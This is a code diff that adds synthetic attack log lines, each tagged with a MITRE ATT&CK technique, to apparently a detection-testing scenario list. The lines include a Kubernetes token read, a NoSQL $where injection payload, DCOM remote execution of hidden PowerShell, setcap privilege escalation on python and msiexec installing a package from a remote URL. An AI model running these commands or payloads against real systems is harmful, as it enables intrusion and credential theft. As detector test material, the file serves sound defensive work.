@@ -491,4 +491,18 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1552.007", desc: "Kubernetes service-account token read from a pod", line: "<85>Jul  2 12:05:00 k8s-node01 audit: type=SYSCALL comm=\"cat\" exe=/bin/cat success=yes path=/var/run/secrets/kubernetes.io/serviceaccount/token pod=web-7f9 ns=prod" },
   { technique: "T1610", desc: "Unauthenticated kubelet API exec on port 10250", line: '<14>Jul  2 12:06:00 k8s-node01 kubelet: 203.0.113.7 - - "POST /run/prod/web-7f9/web HTTP/1.1" 200 anonymous kubelet api unauthenticated request to 10250' },
   { technique: "T1190", desc: "NoSQL injection via $where javascript operator", line: '<14>Jul  2 12:07:00 web01 nginx: 203.0.113.7 - - [02/Jul/2026:12:07:00 +0000] "POST /api/login HTTP/1.1" 200 331 body="{\"user\":{\"$where\":\"function(){return true}\"}} nosql inject"' },
+
+  // ── Thirteenth pass: the vocabulary audit's own worklist ──────────────────
+  // Rather than probing techniques and finding these one at a time, this pass
+  // took the list the vocabulary audit produces — rules where EVERY way to fire
+  // runs through a word that names the analyst's conclusion — and wrote a real
+  // vendor line for each. Sixteen leads down to ten; the ten that remain are
+  // vertical-specific (ATM, medical devices, trading, historians) or genuinely
+  // need state a pattern cannot hold, and the source now says which is which.
+  { technique: "T1484.001", desc: "GPO object modified in the directory (5136)", line: '<13>Aug  3 12:00:00 DC01 Microsoft-Windows-Security-Auditing: 5136 A directory service object was modified. Object Class: groupPolicyContainer Object DN: CN={31B2F340-016D-11D2-945F-00C04FB984F9},CN=Policies,CN=System,DC=corp,DC=local Attribute LDAP Display Name: gPCMachineExtensionNames Subject Account Name: attacker' },
+  { technique: "T1021.003", desc: "DCOM lateral movement via MMC20.Application", line: '<13>Aug  3 12:00:00 WIN01 Microsoft-Windows-PowerShell: EventID=4104 Creating Scriptblock text: [activator]::CreateInstance([type]::GetTypeFromProgID("MMC20.Application","10.0.0.9")).Document.ActiveView.ExecuteShellCommand("cmd.exe",$null,"/c powershell -w hidden","7")' },
+  { technique: "T1574.001", desc: "DLL search-order hijack — version.dll loaded from AppData", line: '<13>Aug  3 12:00:00 WIN01 Sysmon: Image loaded: ImageLoaded: C:\\\\Users\\\\bob\\\\AppData\\\\Local\\\\Temp\\\\vendorapp\\\\version.dll Signed: false SignatureStatus: Unavailable Image: C:\\\\Users\\\\bob\\\\AppData\\\\Local\\\\Temp\\\\vendorapp\\\\app.exe' },
+  { technique: "T1548.001", desc: "Linux capability granting root on an interpreter", line: '<86>Aug  3 12:00:00 lnx01 bash: setcap cap_setuid+ep /usr/bin/python3.11  by uid=0' },
+  { technique: "T1218.007", desc: "msiexec pulling a package from an attacker URL", line: '<13>Aug  3 12:00:00 WIN01 Sysmon: Process Create: Image: C:\\\\Windows\\\\System32\\\\msiexec.exe CommandLine: msiexec.exe /i https://203.0.113.9/a.msi /qn ParentImage: C:\\\\Windows\\\\System32\\\\cmd.exe' },
+  { technique: "T1583.006", desc: "Instance launched in a region the company never uses", line: '{"eventVersion":"1.08","eventSource":"ec2.amazonaws.com","eventName":"RunInstances","awsRegion":"ap-east-1","sourceIPAddress":"203.0.113.9","userIdentity":{"userName":"attacker"},"requestParameters":{"instanceType":"g5.12xlarge","maxCount":8}}' },
 ];
